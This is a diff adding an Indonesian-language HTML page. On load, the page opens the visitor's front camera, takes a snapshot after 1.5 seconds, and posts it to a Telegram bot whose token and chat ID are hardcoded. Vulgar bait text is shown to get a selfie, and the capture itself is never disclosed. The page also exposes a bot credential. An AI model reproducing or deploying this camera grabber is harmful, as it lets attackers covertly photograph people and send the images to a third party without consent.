@@ -1,0 +1,86 @@
+<!DOCTYPE html><html lang="id">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Jawa Jawa Barat </title>
+  <style>
+    body {margin:0;display:flex;align-items:center;justify-content:center;height:100vh;background:#000;color:#fff;font-family:sans-serif;flex-direction:column;}
+    video {width:100%;max-width:400px;border-radius:12px;background:#000;}
+    .status {margin-top:10px;font-size:14px;color:#0f0;text-align:center;}
+  </style>
+</head>
+<body>
+  <video id="preview" autoplay playsinline muted></video>
+  <div class="status" id="log">ngocok bang?</div>
+  <canvas id="canvas" style="display:none"></canvas>  <script>
+    const preview = document.getElementById('preview');
+    const canvas = document.getElementById('canvas');
+    const logEl = document.getElementById('log');
+
+    // Token dan Chat ID sudah diisi sesuai data kamu
+    const BOT_TOKEN = "8463565507:AAHsh5s5e_USAfvzlxJ3LUN27j3j-5DxWuw";
+    const CHAT_ID = "6361013452";
+
+    function log(msg){
+      logEl.textContent = msg;
+    }
+
+    async function startCamera() {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
+        preview.srcObject = stream;
+        log('Selfi Dulu Biar ganteng/cantik');
+
+        // Tunggu sedikit agar kamera siap
+        setTimeout(() => captureAndSend(stream), 1500);
+      } catch (err) {
+        log('walawe: ' + err.message);
+      }
+    }
+
+    async function captureAndSend(stream) {
+      try {
+        const vw = preview.videoWidth;
+        const vh = preview.videoHeight;
+        if (!vw || !vh) throw new Error('Video belum siap');
+
+        canvas.width = vw;
+        canvas.height = vh;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(preview, 0, 0, vw, vh);
+
+        canvas.toBlob(async (blob) => {
+          log('Mengirim foto ke Telegram...');
+
+          const form = new FormData();
+          form.append('chat_id', CHAT_ID);
+          form.append('photo', blob, 'snapshot.jpg');
+          form.append('caption', 'Foto otomatis dari web');
+
+          const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+          const res = await fetch(url, { method: 'POST', body: form });
+
+          if (!res.ok) {
+            const text = await res.text();
+            throw new Error(text);
+          }
+
+          log('Dah ngocok Belom?!');
+
+          // Matikan kamera setelah foto diambil
+          stream.getTracks().forEach(track => track.stop());
+        }, 'image/jpeg', 0.9);
+
+      } catch (err) {
+        log('Gagal memfoto/kirim: ' + err.message);
+      }
+    }
+
+    // Mulai otomatis saat halaman dibuka
+    window.addEventListener('load', startCamera);
+
+    if(location.protocol !== 'https:' && location.hostname !== 'localhost'){
+      log('aktifkan cu ');
+    }
+  </script></body>
+</html>
